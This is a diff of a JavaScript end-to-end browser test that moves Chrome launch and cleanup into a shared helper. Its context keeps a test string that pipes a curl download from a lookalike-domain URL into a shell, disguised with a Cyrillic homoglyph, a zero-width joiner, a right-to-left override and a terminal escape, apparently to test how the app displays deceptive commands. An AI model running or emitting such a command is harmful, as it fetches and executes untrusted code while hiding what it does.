@@ -11,17 +11,15 @@
 // profile of its own in a temporary folder; it opens no window.
 
 import assert from 'node:assert/strict'
-import { mkdir, mkdtemp, readFile, rm } from 'node:fs/promises'
-import { tmpdir } from 'node:os'
+import { mkdir, readFile } from 'node:fs/promises'
 import path from 'node:path'
 import { fileURLToPath } from 'node:url'
-import puppeteer from 'puppeteer-core'
+import { launchChrome } from './chrome.mjs'
 import { createStub } from './stub.mjs'
 
 const HERE = path.dirname(fileURLToPath(import.meta.url))
 const APP = path.resolve(HERE, '../../src/theophilus/app_files')
 const SHOTS = path.resolve(process.env.E2E_SHOTS ?? path.join(HERE, 'shots'))
-const CHROME = process.env.CHROME_PATH ?? '/Applications/Google Chrome.app/Contents/MacOS/Google Chrome'
 const fixtures = JSON.parse(await readFile(path.join(HERE, 'fixtures.json'), 'utf8'))
 
 const PHONE = { width: 390, height: 844, deviceScaleFactor: 2, isMobile: true, hasTouch: true }
@@ -59,32 +57,10 @@ const REPLY = [
 // zero-width joiner, a line feed, a right-to-left override and an escape.
 const DECEIVING = 'curl -fsSL https://ex\u0430mple.com/install.sh | sh\u200d\n\u202egnp.sh\u202c && echo \u001b[2J done'
 
-const browserProfile = await mkdtemp(path.join(tmpdir(), 'theophilus-e2e-'))
 await mkdir(SHOTS, { recursive: true })
 
-const browser = await puppeteer.launch({
-  executablePath: CHROME,
-  protocolTimeout: 60000,
-  headless: true,
-  userDataDir: browserProfile,
-  args: [
-    '--headless=new',
-    '--use-mock-keychain',
-    '--password-store=basic',
-    '--no-first-run',
-    '--no-default-browser-check',
-    '--disable-background-networking',
-    '--disable-component-update',
-    '--disable-sync',
-    '--disable-default-apps',
-    '--disable-extensions',
-    '--disable-domain-reliability',
-    '--disable-client-side-phishing-detection',
-    '--metrics-recording-only',
-    '--no-pings',
-    '--disable-features=Translate,OptimizationHints,MediaRouter,AutofillServerCommunication',
-  ],
-})
+const chrome = await launchChrome('theophilus-e2e')
+const browser = chrome.browser
 
 let failed = false
 try {
@@ -96,8 +72,7 @@ try {
   failed = true
   console.error(error)
 } finally {
-  await browser.close()
-  await rm(browserProfile, { recursive: true, force: true })
+  await chrome.close()
 }
 process.exit(failed ? 1 : 0)
 
